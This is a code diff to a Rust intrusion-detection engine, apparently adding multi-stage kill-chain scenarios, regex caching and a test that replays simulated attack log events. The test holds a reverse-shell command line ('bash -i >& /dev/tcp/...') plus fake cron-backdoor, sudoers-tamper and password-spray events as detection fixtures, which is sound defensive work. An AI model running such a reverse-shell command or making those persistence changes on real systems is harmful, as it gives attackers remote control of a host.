@@ -8,6 +8,7 @@ use aegis_common::{
 use serde::{Deserialize, Serialize};
 use anyhow::Result;
 use dashmap::DashMap;
+use once_cell::sync::Lazy;
 use parking_lot::RwLock;
 use smallvec::SmallVec;
 use std::collections::{HashMap, VecDeque};
@@ -20,6 +21,8 @@ use tokio::sync::mpsc;
 use tokio::time::interval;
 use tracing::{debug, info, warn};
 use uuid::Uuid;
+
+static REGEX_CACHE: Lazy<DashMap<String, Option<regex::Regex>>> = Lazy::new(DashMap::new);
 
 /// Configuration for the leaky bucket engine
 #[derive(Debug, Clone)]
@@ -264,6 +267,38 @@ impl DetectionEngine {
         self.buckets.retain(|k, _| k.rule_id != rule_id);
     }
 
+    /// Add or update a multi-stage scenario
+    pub fn add_scenario(&self, scenario: ScenarioConfig) {
+        let mut scenarios = self.scenarios.write();
+        scenarios.insert(scenario.id.clone(), scenario);
+    }
+
+    /// List all configured multi-stage scenarios
+    pub fn list_scenarios(&self) -> Vec<ScenarioConfig> {
+        self.scenarios.read().values().cloned().collect()
+    }
+
+    /// Clear bucket cooldowns and scenario state for an explicitly unblocked target
+    pub fn clear_target_cooldown(&self, target: &DecisionTarget) {
+        if let DecisionTarget::Ip { ip } = target {
+            let group_val = GroupValue::Ip(*ip);
+            for mut entry in self.buckets.iter_mut() {
+                if entry.key().values.contains(&group_val) {
+                    let bucket = entry.value_mut();
+                    bucket.in_cooldown = false;
+                    bucket.cooldown_until = None;
+                    bucket.level = 0.0;
+                    bucket.events.clear();
+                    if let Some(ref mut dt) = bucket.distinct_tracker {
+                        dt.values.clear();
+                    }
+                }
+            }
+            let suffix = format!(":{}", ip);
+            self.scenario_states.retain(|k, _| !k.ends_with(&suffix));
+        }
+    }
+
     /// Add a parser
     pub fn add_parser(&self, parser: Parser) {
         let mut parsers = self.parsers.write();
@@ -316,11 +351,14 @@ impl DetectionEngine {
                     let mut alert = self.create_alert(event, rule, &evaluation);
                     let mut created_decisions = Vec::with_capacity(rule.actions.len());
                     for action in &rule.actions {
-                        let decision = self.create_decision(event, rule, action, &evaluation, alert.id);
-                        if alert.decision_id.is_none() {
-                            alert.decision_id = Some(decision.id);
+                        if let Some(decision) =
+                            self.create_decision(event, rule, action, &evaluation, alert.id)
+                        {
+                            if alert.decision_id.is_none() {
+                                alert.decision_id = Some(decision.id);
+                            }
+                            created_decisions.push(decision);
                         }
-                        created_decisions.push(decision);
                     }
 
                     generated_alerts.push(alert.clone());
@@ -371,6 +409,14 @@ impl DetectionEngine {
                 aegis_common::EventPayload::Text(s) => Some(s.clone()),
                 aegis_common::EventPayload::Structured(v) => Some(v.to_string()),
                 aegis_common::EventPayload::Syslog { message, .. } => Some(message.clone()),
+                aegis_common::EventPayload::ProcessEvent(p) => {
+                    Some(format!("{} {}", p.exe, p.args.join(" ")))
+                }
+                aegis_common::EventPayload::FileEvent(f) => Some(f.path.clone()),
+                _ => None,
+            },
+            "process_exe" => match &event.payload {
+                aegis_common::EventPayload::ProcessEvent(p) => Some(p.exe.clone()),
                 _ => None,
             },
             "uri" => match &event.payload {
@@ -420,9 +466,15 @@ impl DetectionEngine {
                             Some(s) => s.to_string(),
                             None => v.to_string(),
                         };
-                        regex::Regex::new(pattern)
-                            .map(|re| re.is_match(&text))
-                            .unwrap_or(false)
+                        if let Some(entry) = REGEX_CACHE.get(pattern) {
+                            return entry.value().as_ref().map_or(false, |re| re.is_match(&text));
+                        }
+                        let compiled = regex::Regex::new(pattern).ok();
+                        let matched = compiled.as_ref().map_or(false, |re| re.is_match(&text));
+                        if REGEX_CACHE.len() < 1024 {
+                            REGEX_CACHE.insert(pattern.clone(), compiled);
+                        }
+                        matched
                     })
                     .unwrap_or(false)
             }
@@ -447,22 +499,23 @@ impl DetectionEngine {
 
     /// Process scenarios (attack chains) for an event
     async fn process_scenarios(&self, event: &SecurityEvent) -> Result<()> {
-        let scenarios = self.scenarios.read();
-        for scenario in scenarios.values() {
-            if !scenario.enabled {
-                continue;
-            }
+        let Some(source_ip) = event.extracted.source_ip else {
+            return Ok(());
+        };
 
-            // Check if event matches the first stage or a required stage
-            let source_ip = event.extracted.source_ip;
-            if source_ip.is_none() {
-                continue;
-            }
+        let active_scenarios: Vec<ScenarioConfig> = self
+            .scenarios
+            .read()
+            .values()
+            .filter(|s| s.enabled)
+            .cloned()
+            .collect();
 
-            let source_ip = source_ip.unwrap();
+        for scenario in active_scenarios {
             let scenario_key = format!("{}:{}", scenario.id, source_ip);
-            
-            let mut state_ref = self.scenario_states.entry(scenario_key.clone())
+            let mut state_ref = self
+                .scenario_states
+                .entry(scenario_key.clone())
                 .or_insert_with(|| ScenarioState {
                     config: scenario.clone(),
                     completed_stages: HashMap::new(),
@@ -470,79 +523,137 @@ impl DetectionEngine {
                     triggered: false,
                 });
 
+            let now = chrono::Utc::now();
             let expired = {
                 let state = state_ref.value();
                 if state.triggered {
                     continue;
                 }
-                let now = chrono::Utc::now();
                 let elapsed = now.signed_duration_since(state.started_at).num_seconds().max(0) as u64;
                 elapsed > scenario.window
             };
 
             if expired {
-                // Drop DashMap guard before removing to avoid self-deadlock
                 drop(state_ref);
                 self.scenario_states.remove(&scenario_key);
-                continue;
+                state_ref = self
+                    .scenario_states
+                    .entry(scenario_key.clone())
+                    .or_insert_with(|| ScenarioState {
+                        config: scenario.clone(),
+                        completed_stages: HashMap::new(),
+                        started_at: now,
+                        triggered: false,
+                    });
             }
 
-            let state = state_ref.value_mut();
-
-            // Check which stage this event matches
-            for stage in &scenario.stages {
-                // Simple matching - check if event matches the stage rule
-                let rule_id = &stage.rule_id;
+            let mut triggered_now = false;
+            {
+                let state = state_ref.value_mut();
                 let rules = self.rules.read();
-                if let Some(rule) = rules.get(rule_id) {
-                    if self.matches_filter(event, &rule.filter) {
-                        // Check if prerequisites are met
-                        let mut prereqs_met = true;
-                        for req in &stage.requires {
-                            if !state.completed_stages.contains_key(req) {
-                                prereqs_met = false;
-                                break;
-                            }
-                        }
 
-                        if prereqs_met {
-                            state.completed_stages.insert(stage.name.clone(), chrono::Utc::now());
-                            
-                            // Check if all stages completed
-                            let all_completed = scenario.stages.iter()
-                                .all(|s| state.completed_stages.contains_key(&s.name));
-                            
-                            if all_completed && !state.triggered {
-                                state.triggered = true;
-                                
-                                // Trigger scenario actions
-                                for action in &scenario.actions {
-                                    let decision = Decision {
-                                        id: Uuid::new_v4(),
-                                        alert_id: Uuid::new_v4(),
-                                        created_at: chrono::Utc::now(),
-                                        expires_at: scenario.duration.map(|d| chrono::Utc::now() + chrono::Duration::seconds(d as i64)),
-                                        action: *action,
-                                        scope: aegis_common::DecisionScope::Ip,
-                                        target: DecisionTarget::Ip { ip: "0.0.0.0".parse().unwrap() }, // Will be overridden
-                                        reason: format!("Scenario '{}' completed", scenario.name),
-                                        rule_id: scenario.id.clone(),
-                                        source: aegis_common::DecisionSource::Local,
-                                        enforced: false,
-                                        enforcement_results: HashMap::new(),
-                                    };
-                                    
-                                    // Update target with source IP if available
-                                    if let Some(source_ip) = event.extracted.source_ip {
-                                        let decision = Decision {
-                                            target: DecisionTarget::Ip { ip: source_ip },
-                                            ..decision.clone()
-                                        };
-                                        let _ = self.decision_tx.try_send(decision);
-                                    }
-                                }
-                            }
+                for stage in &scenario.stages {
+                    if state.completed_stages.contains_key(&stage.name) {
+                        continue;
+                    }
+
+                    let stage_matched = stage.rule_id.split('|').any(|rid| {
+                        let rid = rid.trim();
+                        rules
+                            .get(rid)
+                            .map(|rule| self.matches_filter(event, &rule.filter))
+                            .unwrap_or(false)
+                    });
+
+                    if !stage_matched {
+                        continue;
+                    }
+
+                    let prereqs_met = stage.requires.iter().all(|req| {
+                        state
+                            .completed_stages
+                            .get(req)
+                            .map(|ts| {
+                                let age = now.signed_duration_since(*ts).num_seconds().max(0) as u64;
+                                age <= stage.window
+                            })
+                            .unwrap_or(false)
+                    });
+
+                    if prereqs_met {
+                        if state.completed_stages.is_empty() {
+                            state.started_at = now;
                         }
+                        state.completed_stages.insert(stage.name.clone(), now);
+
+                        if scenario
+                            .stages
+                            .iter()
+                            .all(|s| state.completed_stages.contains_key(&s.name))
+                            && !state.triggered
+                        {
+                            state.triggered = true;
+                            triggered_now = true;
+                        }
+                    }
+                }
+            }
+            drop(state_ref);
+
+            if triggered_now {
+                let alert_id = Uuid::new_v4();
+                let mut first_decision_id = None;
+                let mut pending_decisions = Vec::with_capacity(scenario.actions.len());
+
+                for action in &scenario.actions {
+                    let decision = Decision {
+                        id: Uuid::new_v4(),
+                        alert_id,
+                        created_at: now,
+                        expires_at: scenario
+                            .duration
+                            .map(|d| now + chrono::Duration::seconds(d as i64)),
+                        action: *action,
+                        scope: aegis_common::DecisionScope::Ip,
+                        target: DecisionTarget::Ip { ip: source_ip },
+                        reason: format!("Multi-stage scenario '{}' completed", scenario.name),
+                        rule_id: scenario.id.clone(),
+                        source: aegis_common::DecisionSource::Local,
+                        enforced: false,
+                        enforcement_results: HashMap::new(),
+                    };
+                    if first_decision_id.is_none() {
+                        first_decision_id = Some(decision.id);
+                    }
+                    pending_decisions.push(decision);
+                }
+
+                let alert = Alert {
+                    id: alert_id,
+                    timestamp: now,
+                    rule_id: scenario.id.clone(),
+                    rule_name: scenario.name.clone(),
+                    severity: Severity::Critical,
+                    category: event.category,
+                    source_ip: Some(source_ip),
+                    dest_ip: event.extracted.dest_ip,
+                    message: format!(
+                        "Multi-stage kill chain '{}' completed by {}",
+                        scenario.name, source_ip
+                    ),
+                    events: vec![event.id],
+                    metadata: scenario.metadata.clone(),
+                    decision_id: first_decision_id,
+                };
+
+                self.stats.alerts_generated.fetch_add(1, Ordering::Relaxed);
+                let _ = self.alert_tx.try_send(alert);
+
+                for decision in pending_decisions {
+                    if let Err(e) = self.decision_tx.try_send(decision) {
+                        warn!("Failed to send scenario decision: {}", e);
+                    } else {
+                        self.stats.decisions_created.fetch_add(1, Ordering::Relaxed);
                     }
                 }
             }
@@ -752,27 +863,50 @@ impl DetectionEngine {
     }
 
     /// Create decision from evaluation
-    fn create_decision(&self, event: &SecurityEvent, rule: &BehavioralRule, action: &DecisionAction, eval: &BucketEvaluation, alert_id: Uuid) -> Decision {
-        let target = event.extracted.source_ip
-            .map(|ip| DecisionTarget::Ip { ip })
-            .unwrap_or_else(|| DecisionTarget::Ip { ip: "0.0.0.0".parse().unwrap() });
+    fn create_decision(
+        &self,
+        event: &SecurityEvent,
+        rule: &BehavioralRule,
+        action: &DecisionAction,
+        eval: &BucketEvaluation,
+        alert_id: Uuid,
+    ) -> Option<Decision> {
+        let (target, scope) = if let Some(ip) = event.extracted.source_ip {
+            (DecisionTarget::Ip { ip }, aegis_common::DecisionScope::Ip)
+        } else if *action == DecisionAction::Alert {
+            if let Some(path) = &event.extracted.path {
+                (
+                    DecisionTarget::FilePath { path: path.clone() },
+                    aegis_common::DecisionScope::FilePath,
+                )
+            } else {
+                return None;
+            }
+        } else {
+            return None;
+        };
 
-        let duration = rule.duration.map(|d| chrono::Utc::now() + chrono::Duration::seconds(d as i64));
+        let duration = rule
+            .duration
+            .map(|d| chrono::Utc::now() + chrono::Duration::seconds(d as i64));
 
-        Decision {
+        Some(Decision {
             id: Uuid::new_v4(),
             alert_id,
             created_at: chrono::Utc::now(),
             expires_at: duration,
             action: *action,
-            scope: aegis_common::DecisionScope::Ip,
+            scope,
             target,
-            reason: eval.alert_message.clone().unwrap_or_else(|| format!("Rule '{}' triggered", rule.name)),
+            reason: eval
+                .alert_message
+                .clone()
+                .unwrap_or_else(|| format!("Rule '{}' triggered", rule.name)),
             rule_id: rule.id.clone(),
             source: DecisionSource::Local,
             enforced: false,
             enforcement_results: HashMap::new(),
-        }
+        })
     }
 
     /// Update LRU access time
@@ -1201,5 +1335,184 @@ mod tests {
             let _ = engine.record_metric("events_ingested", 1.0);
         }
         assert_eq!(engine.stats().metrics_tracked, 1);
+    }
+
+    #[tokio::test]
+    async fn threat_hunting_rules_and_killchain_scenario_trigger() {
+        let (alert_tx, mut alert_rx) = mpsc::channel(64);
+        let (decision_tx, mut decision_rx) = mpsc::channel(64);
+        let engine = DetectionEngine::new(EngineConfig::default(), alert_tx, decision_tx);
+
+        for rule_yaml in [
+            include_str!("../../aegis-rules/rules/ssh-bruteforce.yaml"),
+            include_str!("../../aegis-rules/rules/http-4xx-flood.yaml"),
+            include_str!("../../aegis-rules/rules/port-scan.yaml"),
+            include_str!("../../aegis-rules/rules/reverse-shell-c2.yaml"),
+            include_str!("../../aegis-rules/rules/privesc-sudo-tamper.yaml"),
+            include_str!("../../aegis-rules/rules/persistence-implant.yaml"),
+            include_str!("../../aegis-rules/rules/distributed-password-spray.yaml"),
+        ] {
+            let rule: BehavioralRule = serde_yaml::from_str(rule_yaml).expect("parse rule yaml");
+            engine.add_rule(rule);
+        }
+        let scenario: ScenarioConfig =
+            serde_yaml::from_str(include_str!("../../aegis-rules/rules/killchain-recon-to-exploit.yaml"))
+                .expect("parse scenario yaml");
+        engine.add_scenario(scenario);
+
+        // 1. Reverse shell T1059 triggers immediately
+        let rev_ip: IpAddr = "198.51.100.200".parse().unwrap();
+        let rev_event = SecurityEvent {
+            id: Uuid::new_v4(),
+            timestamp: Utc::now(),
+            ingested_at: Utc::now(),
+            source: EventSource::File {
+                path: "/var/log/syslog".to_string(),
+                line_number: 1,
+            },
+            category: EventCategory::Unknown,
+            payload: EventPayload::Text("bash -i >& /dev/tcp/198.51.100.200/4444".to_string()),
+            extracted: ExtractedFields {
+                source_ip: Some(rev_ip),
+                ..Default::default()
+            },
+            enrichment: None,
+        };
+        let alerts = engine.process_event(&rev_event).await.unwrap();
+        assert!(alerts.iter().any(|a| a.rule_id == "reverse-shell-c2"));
+        let dec = decision_rx.try_recv().expect("reverse shell decision");
+        assert_eq!(dec.target, DecisionTarget::Ip { ip: rev_ip });
+        assert_eq!(dec.action, DecisionAction::Drop);
+
+        // 2. Privilege escalation + persistence FIM trigger without bogus 0.0.0.0 drop
+        let cron_event = SecurityEvent {
+            id: Uuid::new_v4(),
+            timestamp: Utc::now(),
+            ingested_at: Utc::now(),
+            source: EventSource::Filesystem {
+                path: "/etc/cron.d/backdoor".to_string(),
+                event_type: aegis_common::FsEventType::Create,
+            },
+            category: EventCategory::FileModification,
+            payload: EventPayload::Text("FIM Create on /etc/cron.d/backdoor".to_string()),
+            extracted: ExtractedFields {
+                path: Some("/etc/cron.d/backdoor".to_string()),
+                ..Default::default()
+            },
+            enrichment: None,
+        };
+        let alerts = engine.process_event(&cron_event).await.unwrap();
+        assert!(alerts.iter().any(|a| a.rule_id == "persistence-implant"));
+
+        let sudoers_event = SecurityEvent {
+            id: Uuid::new_v4(),
+            timestamp: Utc::now(),
+            ingested_at: Utc::now(),
+            source: EventSource::Filesystem {
+                path: "/etc/sudoers".to_string(),
+                event_type: aegis_common::FsEventType::Modify,
+            },
+            category: EventCategory::FileModification,
+            payload: EventPayload::Text("FIM Modify on /etc/sudoers".to_string()),
+            extracted: ExtractedFields {
+                path: Some("/etc/sudoers".to_string()),
+                ..Default::default()
+            },
+            enrichment: None,
+        };
+        let alerts = engine.process_event(&sudoers_event).await.unwrap();
+        assert!(alerts.iter().any(|a| a.rule_id == "privesc-sudo-tamper"));
+
+        // 3. Distributed password spray across 8 distinct source IPs targeting same user
+        for i in 1..=8 {
+            let spray_ip: IpAddr = format!("203.0.113.{}", i).parse().unwrap();
+            let ev = SecurityEvent {
+                id: Uuid::new_v4(),
+                timestamp: Utc::now(),
+                ingested_at: Utc::now(),
+                source: EventSource::File {
+                    path: "/var/log/auth.log".to_string(),
+                    line_number: i,
+                },
+                category: EventCategory::Authentication,
+                payload: EventPayload::Text(format!(
+                    "Failed password for admin from 203.0.113.{} port 5000{} ssh2",
+                    i, i
+                )),
+                extracted: ExtractedFields {
+                    source_ip: Some(spray_ip),
+                    user_id: Some("admin".to_string()),
+                    ..Default::default()
+                },
+                enrichment: None,
+            };
+            let alerts = engine.process_event(&ev).await.unwrap();
+            if i == 8 {
+                assert!(alerts.iter().any(|a| a.rule_id == "distributed-password-spray"));
+            }
+        }
+
+        // 4. Multi-stage killchain: Stage 1 (4xx probe) -> Stage 2 (auth failure) from same IP
+        while decision_rx.try_recv().is_ok() {}
+        while alert_rx.try_recv().is_ok() {}
+
+        let kc_ip: IpAddr = "198.51.100.211".parse().unwrap();
+        let stage1 = SecurityEvent {
+            id: Uuid::new_v4(),
+            timestamp: Utc::now(),
+            ingested_at: Utc::now(),
+            source: EventSource::File {
+                path: "/var/log/nginx/access.log".to_string(),
+                line_number: 1,
+            },
+            category: EventCategory::WebAttack,
+            payload: EventPayload::Text("198.51.100.211 GET /admin 404".to_string()),
+            extracted: ExtractedFields {
+                source_ip: Some(kc_ip),
+                status_code: Some(404),
+                path: Some("/admin".to_string()),
+                ..Default::default()
+            },
+            enrichment: None,
+        };
+        engine.process_event(&stage1).await.unwrap();
+        assert!(decision_rx.try_recv().is_err(), "stage 1 alone should not fire killchain");
+
+        let stage2 = SecurityEvent {
+            id: Uuid::new_v4(),
+            timestamp: Utc::now(),
+            ingested_at: Utc::now(),
+            source: EventSource::File {
+                path: "/var/log/auth.log".to_string(),
+                line_number: 2,
+            },
+            category: EventCategory::Authentication,
+            payload: EventPayload::Text(
+                "Failed password for root from 198.51.100.211 port 5555 ssh2".to_string(),
+            ),
+            extracted: ExtractedFields {
+                source_ip: Some(kc_ip),
+                user_id: Some("root".to_string()),
+                ..Default::default()
+            },
+            enrichment: None,
+        };
+        engine.process_event(&stage2).await.unwrap();
+
+        let kc_dec = decision_rx.try_recv().expect("killchain 24h drop decision");
+        assert_eq!(kc_dec.rule_id, "killchain-recon-to-exploit");
+        assert_eq!(kc_dec.action, DecisionAction::Drop);
+        assert_eq!(kc_dec.target, DecisionTarget::Ip { ip: kc_ip });
+        let dur_secs = kc_dec
+            .expires_at
+            .unwrap()
+            .signed_duration_since(kc_dec.created_at)
+            .num_seconds();
+        assert!((86390..=86410).contains(&dur_secs));
+
+        // 5. Explicit unblock clears cooldown so immediate repeat reverse-shell triggers again
+        engine.clear_target_cooldown(&DecisionTarget::Ip { ip: rev_ip });
+        let repeat_alerts = engine.process_event(&rev_event).await.unwrap();
+        assert!(repeat_alerts.iter().any(|a| a.rule_id == "reverse-shell-c2"));
     }
 }
